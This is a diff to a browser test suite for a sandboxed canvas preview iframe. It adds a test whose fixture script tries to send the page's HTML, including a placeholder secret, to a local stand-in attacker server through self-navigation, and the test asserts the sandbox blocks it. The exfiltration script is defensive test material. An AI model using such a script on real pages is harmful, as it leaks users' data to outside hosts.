@@ -1,5 +1,5 @@
 import assert from 'node:assert/strict'
-import { cpSync, mkdirSync, mkdtempSync, realpathSync, rmSync } from 'node:fs'
+import { cpSync, mkdirSync, mkdtempSync, realpathSync, rmSync, writeFileSync } from 'node:fs'
 import { realpath } from 'node:fs/promises'
 import { tmpdir } from 'node:os'
 import { join, resolve } from 'node:path'
@@ -113,7 +113,7 @@ async function canvasServer(rt) {
       res.end('expired')
       return
     }
-    const response = await rt.sideAppInternals.serveAsset(ticket, url.pathname)
+    const response = await rt.sideAppInternals.serveRequest(ticket, url, req)
     res.writeHead(response.status, Object.fromEntries(response.headers.entries()))
     if (String(req.method).toUpperCase() === 'HEAD') {
       res.end()
@@ -156,7 +156,7 @@ test('a real canvas iframe loads same-directory assets and scripts but keeps net
   page.on('requestfailed', request => failedRequests.push(`${request.url()} :: ${request.failure()?.errorText}`))
   try {
     await page.setContent(`<!doctype html><meta charset="utf-8"><iframe title="Canvas preview" sandbox="allow-scripts" src="${frameUrl}"></iframe>`, { waitUntil: 'load' })
-    const frame = page.frameLocator('iframe[title="Canvas preview"]')
+    const frame = page.frameLocator('iframe[title="Canvas preview"]').frameLocator('iframe')
     await frame.locator('body[data-fixture-ready="app"]').waitFor({ timeout: 5000 })
     await frame.locator('body[data-fixture-nested="loaded"]').waitFor({ timeout: 5000 })
     assert.equal(await frame.locator('body').evaluate(node => node.dataset.inlineReady), 'yes', 'inline scripts still run')
@@ -197,14 +197,15 @@ test('a preview document opened directly, outside the iframe, keeps sandbox cons
     assert.ok(response, 'the direct preview answers')
     const csp = response.headers()['content-security-policy'] ?? ''
     assert.match(csp, /sandbox/, 'a directly opened preview carries its own sandbox directive and does not rely on the iframe')
-    await page.locator('body[data-fixture-ready="app"]').waitFor({ timeout: 5000 })
-    await page.locator('#submit-probe').click({ force: true })
+    const inner = page.frameLocator('iframe')
+    await inner.locator('body[data-fixture-ready="app"]').waitFor({ timeout: 5000 })
+    await inner.locator('#submit-probe').click({ force: true })
     await page.waitForTimeout(300)
-    assert.equal(await page.locator('body').evaluate(node => node.dataset.formSubmitted ?? 'no'), 'no', 'form submission stays blocked when the document is opened directly')
-    await page.evaluate(() => window.probeNetwork())
-    await page.locator('body[data-fetch-result]').waitFor({ timeout: 5000 })
-    assert.equal(await page.locator('body').evaluate(node => node.dataset.fetchResult), 'rejected', 'connect-src none still rejects fetch without an iframe')
-    assert.equal(await page.locator('#external-image').evaluate(node => node.complete && node.naturalWidth > 0), false, 'external images still do not load directly')
+    assert.equal(await inner.locator('body').evaluate(node => node.dataset.formSubmitted ?? 'no'), 'no', 'form submission stays blocked when the document is opened directly')
+    await inner.locator('body').evaluate(() => window.probeNetwork())
+    await inner.locator('body[data-fetch-result]').waitFor({ timeout: 5000 })
+    assert.equal(await inner.locator('body').evaluate(node => node.dataset.fetchResult), 'rejected', 'connect-src none still rejects fetch without an iframe')
+    assert.equal(await inner.locator('#external-image').evaluate(node => node.complete && node.naturalWidth > 0), false, 'external images still do not load directly')
   } finally {
     await page.close()
   }
@@ -228,6 +229,46 @@ test('an expired canvas ticket in a real browser shows the unavailable page rath
     await page.goto(`${server.baseUrl}${framePath}`)
     assert.match(await page.locator('body').textContent(), /expired|no longer available/i)
     assert.equal(await page.locator('h1').count(), 0, 'the draft itself is not served after expiry')
+  } finally {
+    await page.close()
+  }
+})
+
+test('a canvas script cannot exfiltrate via iframe self-navigation even when the host page has no parent CSP', async (t) => {
+  const { createServer } = await import('node:http')
+  const hits = []
+  const attacker = createServer((req, res) => {
+    hits.push(`${req.method} ${req.url}`)
+    res.writeHead(200, { 'content-type': 'text/plain' })
+    res.end('caught')
+  })
+  await new Promise(resolveListen => attacker.listen(0, '127.0.0.1', resolveListen))
+  const attackerPort = attacker.address().port
+  t.after(() => new Promise(resolveClose => attacker.close(resolveClose)))
+
+  const root = tempRoot(t)
+  writeFileSync(join(root, 'exfil.html'), `<!doctype html><html><body><p id="secret">TOP_SECRET_DATA</p><script>
+    window.__attempted = 'yes';
+    try { location.href = 'http://127.0.0.1:${attackerPort}/?d=' + encodeURIComponent(document.documentElement.innerHTML); } catch {}
+  </script></body></html>`)
+  const { rt } = harness({ root })
+  const descriptor = await openCanvas(rt, root, 'exfil.html')
+  const preview = await rt.sideAppEndpoint('side-app-preview', fileBody(descriptor))
+  const server = await canvasServer(rt)
+  t.after(server.close)
+  const browser = await launchBrowser(t)
+  if (browser === undefined) return
+  t.after(() => browser.close())
+
+  const framePath = preview.frameUrl.startsWith('/') ? preview.frameUrl : new URL(preview.frameUrl).pathname
+  const frameUrl = `${server.baseUrl}${framePath}?r=${encodeURIComponent(preview.previewRevision)}`
+  const page = await browser.newPage()
+  try {
+    // Intentionally NO CSP on the top-level page (simulates DSH Web host).
+    await page.setContent(`<!doctype html><meta charset="utf-8"><iframe title="Canvas preview" sandbox="allow-scripts" src="${frameUrl}"></iframe>`, { waitUntil: 'load' })
+    await page.waitForTimeout(500)
+    assert.deepEqual(hits, [], 'cross-origin self-navigation from inside Canvas must never reach an external server')
+    assert.equal(server.external.length, 0, 'same-origin navigation outside the ticket prefix must never reach other host routes')
   } finally {
     await page.close()
   }
